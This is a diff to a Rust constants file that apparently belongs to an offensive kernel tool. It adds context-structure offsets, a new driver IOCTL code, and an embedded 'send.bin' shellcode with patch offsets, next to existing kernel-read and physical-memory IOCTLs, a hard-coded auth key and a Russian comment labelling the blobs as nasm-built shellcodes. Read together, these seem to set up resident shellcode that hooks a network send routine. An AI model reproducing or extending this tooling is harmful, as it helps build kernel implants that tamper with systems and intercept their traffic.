@@ -53,6 +53,7 @@ pub const CTX_TYPEFLAG: usize = 0x000;
 pub const CTX_LEN: usize = 0x004;
 pub const CTX_ACK: usize = 0x008;
 pub const CTX_TRIGGER: usize = 0x00C;
+pub const CTX_SEND_T1: usize = 0x010;
 pub const CTX_SOCKET_PTR: usize = 0x018;
 pub const CTX_BUF_PTR: usize = 0x020;
 pub const CTX_SEND_OK: usize = 0x050;
@@ -63,6 +64,8 @@ pub const CTX_TIMEOUTS: usize = 0x070;
 pub const CTX_ARMED: usize = 0x074;
 pub const CTX_REENTER: usize = 0x078;
 pub const CTX_FRAME: usize = 0x300;
+pub const CTX_SEL_FN: usize = 0xDD0;
+pub const CTX_SEL_TRIG: usize = 0xDD8;
 pub const CTX_REALCONN: usize = 0x7D8;
 pub const CTX_SEAL_LEN: usize = 0x7E0;
 pub const CTX_LOCK: usize = 0xD00;
@@ -99,6 +102,7 @@ pub const IOCTL_ALLOC: u32 = 0x221A6C;
 pub const IOCTL_PHYS: u32 = 0x221A70;
 pub const IOCTL_KREAD: u32 = 0x221A74;
 pub const IOCTL_LOOKUP_MODULE: u32 = 0x221A78;
+pub const IOCTL_ENCRYPT_T1: u32 = 0x221AC4;
 pub const IOCTL_AUTH: u32 = 0x221AA8;
 pub const AUTH_KEY: [u8; 32] = [
     0xa7, 0x1c, 0x4e, 0x93, 0x82, 0x5d, 0xb6, 0xf0, 0x18, 0x6b, 0xcc, 0x47, 0x29, 0xe5, 0x3a,
@@ -130,6 +134,10 @@ pub const WRITE_PROTECTS: [u32; 4] = [0x04, 0x08, 0x40, 0x80];
 
 // --- шеллкоды (уже собраны nasm в dzr/npy/resident) --------------------------
 pub const TYPE2_BIN: &[u8] = include_bytes!("../../npy/resident/type2.bin");
+pub const SEND_BIN: &[u8] = include_bytes!("../resident/send.bin");
+pub const SEND_CTX_PATCH: usize = 15;
+pub const SEND_TARGET_PATCH: usize = 654;
+pub const SEND_PROLOGUE_PATCH: usize = 629;
 pub const TYPE2_CTX_PATCH: usize = 15;
 pub const TYPE2_TARGET_PATCH: usize = 559;
 pub const TYPE2_PROLOGUE_PATCH: usize = 534;
